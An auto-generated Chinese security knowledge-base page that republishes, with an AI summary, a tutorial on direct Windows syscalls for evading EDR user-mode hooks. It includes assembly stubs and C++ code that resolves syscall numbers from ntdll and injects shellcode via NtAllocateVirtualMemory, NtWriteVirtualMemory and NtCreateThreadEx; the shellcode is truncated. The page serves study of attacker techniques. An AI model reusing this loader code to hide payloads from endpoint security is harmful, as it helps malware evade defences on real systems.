@@ -1,0 +1,310 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>系统调用 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>系统调用</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：系统调用(syscall)</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-10-02
+ · 作者：share · <a href="https://xz.aliyun.com/news/92911" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">二进制安全</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：无文件攻击、防御规避        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">该文章系统性地讲解了通过直接系统调用绕过 EDR 用户态 Hook 的技术，属于典型的防御规避与无文件攻击技术类文章。
+
+- 攻击原理
+文章首先剖析了 EDR 的检测机制：多数 EDR 采用 Inline Hook 技术，在内存中插入 jmp 指令将执行流劫持到 hooking.dll，由 EDR 研判 API 调用是否恶意，恶意则终止执行。绕过思路是跳过被 Hook 的 ntdll.dll 函数，直接通过 syscall 指令进入内核，使 EDR 的用户态监控完全失效。
+
+- 攻击详情
+文章介绍了四种 SSN（系统服务号）获取技术：
+1. 直接调用：从 ntdll.dll 文件中读取函数汇编，偏移 4 字节处即 SSN，随后在自身模块 .text 段直接执行 syscall；
+2. 硬编码：将 SSN 直接写入汇编代码（mov eax, ssn_xxx）；
+3. Hell&#39;s Gate（地狱之门）：当目标函数被 Hook 时，利用 SSN 在 ntdll 中按序排列的特征，向上/向下搜索未被 Hook 的相邻函数（通过 0x4C 0x8B 0xD1 0xB8 特征码判断 stub 完整性），根据函数间隔推算目标 SSN；
+4. FreshyCalls：完全不依赖汇编指令，通过 PEB-&gt;Ldr 遍历模块链表定位 ntdll 基址，解析导出表收集所有 Zw* 函数，按地址排序后以排序下标直接推算 SSN，天然免疫 Hook。
+
+- 攻击特征
+1. 完整的无文件攻击链演示：通过直接 syscall 依次调用 NtAllocateVirtualMemory（分配 RWX 内存）、NtWriteVirtualMemory（写入 shellcode）、NtCreateThreadEx（创建线程执行），全程不落地文件；
+2. 检测特征：syscall 指令出现在非 ntdll 模块的 .text 段（正常应在 ntdll 内），这是 EDR 可识别的异常点；
+3. 技术组合：shellcode 动态解析 user32.dll 的 MessageBoxA 地址并注入，展示了从内存分配、代码写入到线程执行的端到端注入流程；
+4. 该技术是 Cobalt Strike 等主流攻击框架及 APT 组织常用的用户态 EDR 规避手段，常与间接 syscall、硬件断点 Hook 检测等技术组合使用。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T19:26:16</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>系统调用(syscall)</p>
+    <div class="analysis" style="white-space:pre-wrap;">Syscall
+用户态 API Hook 让 EDR 能动态审查 Windows API。多数 EDR 用
+Inline Hook
+：在内存里插入
+jmp
+，把执行流拐进 EDR 的
+hooking.dll
+。
+研判当前 Windows API 不是恶意，就跳回
+ntdll.dll
+，再
+syscall
+进内核；研判是恶意，就终止执行。
+要看真正的汇编和
+SSN
+，必须去
+ntdll.dll
+文件里看函数。其他地方往往只能看到跳进这个文件，看不到具体指令。
+; __int64 NtSetUuidSeed()
+                public NtSetUuidSeed
+NtSetUuidSeed   proc near               ; DATA XREF: .rdata:0000000180177C74↓o
+                                        ; .rdata:off_1801B8128↓o ...
+                mov     r10, rcx        ; NtSetUuidSeed
+                mov     eax, 1C3h
+                test    byte ptr ds:7FFE0308h, 1
+                jnz     short loc_180164615
+                syscall                 ; Low latency system call
+                retn
+; ---------------------------------------------------------------------------
+loc_180164615:                          ; CODE XREF: NtSetUuidSeed+10↑j
+                int     2Eh             ; DOS 2+ internal - EXECUTE COMMAND
+                                        ; DS:SI -&gt; counted CR-terminated command string
+                retn
+NtSetUuidSeed   endp
+在 IDA 里看这些 SSN 会发现是按顺序排的，比如 110、111，一直排到最后一个。
+直接调用
+就是直接获取 SSN，然后
+syscall
+进内核执行。可能被发现：这段汇编一般在
+ntdll
+里，实际却落在本模块
+.text
+，有异常会被检测。
+硬编码
+：直接把 SSN 写进汇编。
+动态解析 SSN
+：加载
+ntdll.dll
+，找到目标函数，偏移 4 字节就是 SSN。
+汇编
+.data
+public ssn_alloc
+public ssn_write
+public ssn_create
+ssn_alloc  DWORD 0
+ssn_write  DWORD 0
+ssn_create DWORD 0
+
+.code
+public sysall
+public syswir
+public syscrea
+
+sysall PROC
+	mov r10, rcx
+	mov eax, ssn_alloc
+	syscall
+	ret
+sysall ENDP
+
+syswir PROC
+	mov r10, rcx
+	mov eax, ssn_write
+	syscall
+	ret
+syswir ENDP
+
+syscrea PROC
+	mov r10, rcx
+	mov eax, ssn_create
+	syscall
+	ret
+syscrea ENDP
+
+END
+源码
+#include&lt;iostream&gt;
+#include&lt;stdio.h&gt;
+#include&lt;Windows.h&gt;
+#include&lt;winternl.h&gt;
+using namespace std;
+extern &#34;C&#34; NTSTATUS sysall(
+	HANDLE a,PVOID* b,ULONG_PTR c,PSIZE_T d,ULONG e,ULONG f
+);
+extern &#34;C&#34; NTSTATUS syswir(
+	HANDLE a,PVOID b,PVOID c,SIZE_T d,PSIZE_T e
+);
+extern &#34;C&#34; NTSTATUS syscrea(
+	PHANDLE a, ACCESS_MASK b, PVOID c, HANDLE e, PVOID f, PVOID g, ULONG h, SIZE_T i, SIZE_T j, SIZE_T k, PVOID m
+);
+extern &#34;C&#34; DWORD ssn_alloc;
+extern &#34;C&#34; DWORD ssn_write;
+extern &#34;C&#34; DWORD ssn_create;
+
+DWORD readssn(const char* name)
+{
+	HMODULE dll = GetModuleHandleA(&#34;ntdll.dll&#34;);
+	BYTE* addr = (BYTE*)GetProcAddress(dll, name);
+	if (!addr)
+		return 0;
+	if (addr[0] == 0x4C &amp;&amp; addr[1] == 0x8B &amp;&amp; addr[2] == 0xD1 &amp;&amp; addr[3] == 0xB8)
+		return *(DWORD*)(addr + 4);
+	return 0;
+}
+int main()
+{
+	HMODULE user32 = LoadLibraryA(&#34;user32.dll&#34;);
+	FARPROC pMessageBoxA = GetProcAddress(user32, &#34;MessageBoxA&#34;);
+	ssn_alloc = readssn(&#34;NtAllocateVirtualMemory&#34;);
+	ssn_write = readssn(&#34;NtWriteVirtualMemory&#34;);
+	ssn_create = readssn(&#34;NtCreateThreadEx&#34;);
+	printf(&#34;ssn alloc=%X write=%X create=%X\n&#34;, ssn_alloc, ssn_write, ssn_create);
+	if (!ssn_alloc || !ssn_write || !ssn_create)
+		return 1;
+	unsigned char shellcode[] = {
+		0x48, 0x83, 0xEC, 0x28,
+		0x48, 0x31, 0xC9,
+		0x48, 0x8D, 0x15, 0x1B, 0x00, 0x00, 0x00,
+		0x4C, 0x8D, 0x05, 0x24, 0x00, 0x00, 0x00,
+		0x4D, 0x31, 
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
